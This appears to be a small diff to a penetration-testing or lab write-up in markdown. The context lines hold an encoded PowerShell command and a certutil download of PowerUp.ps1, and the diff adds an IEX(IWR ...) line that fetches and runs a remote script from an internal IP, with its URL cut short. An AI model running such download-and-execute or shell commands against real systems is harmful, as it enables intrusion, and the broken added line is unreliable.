@@ -348,6 +348,7 @@ powershell -e JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdA
 ```
 bash
 certutil -urlcache -split -f "http://10.10.15.231:8000/PowerUp.ps1" PowerUp.ps1
+IEX(IWR http://10.27.210.43:8000/PowerUp.) -UseBasicParsing  
 ```
 
 ### MailService discovery through CLI
